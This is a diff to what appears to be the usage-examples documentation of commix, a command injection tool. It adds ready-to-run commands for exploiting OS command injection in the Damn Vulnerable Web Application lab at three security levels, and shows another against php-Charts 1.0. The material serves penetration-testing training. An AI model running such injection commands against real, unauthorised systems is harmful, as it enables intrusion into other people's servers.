@@ -1,7 +1,16 @@
 #### 1. Exploiting [Damn Vulnerable Web Application](http://www.dvwa.co.uk/):
+1. Low level OS command injection:
+
+`python commix.py --url="http://192.168.178.58/DVWA-1.0.8/vulnerabilities/exec/#" --data="ip=127.0.0.1&Submit=submit" --cookie="security=low; PHPSESSID=nq30op434117mo7o2oe5bl7is4"`
+
+2. Medium level OS command injection:
 
 `python commix.py --url="http://192.168.178.58/DVWA-1.0.8/vulnerabilities/exec/#" --data="ip=127.0.0.1&Submit=submit" --cookie="security=medium; PHPSESSID=nq30op434117mo7o2oe5bl7is4"`
-    
+
+3. High level OS command injection:
+
+`python commix.py --url="http://192.168.178.58/DVWA-1.0.8/vulnerabilities/exec/#" --data="ip=127.0.0.1&Submit=submit" --cookie="security=high; PHPSESSID=nq30op434117mo7o2oe5bl7is4" --technique=f --web-root="/var/www/html/"`
+   
 #### 2. Exploiting [php-Charts 1.0](http://www.exploit-db.com/exploits/25496/) using injection payload suffix & prefix string:
 
 `python commix.py --url="http://192.168.178.55/php-charts_v1.0/wizard/index.php?type=test" --prefix="'" --suffix="//"`
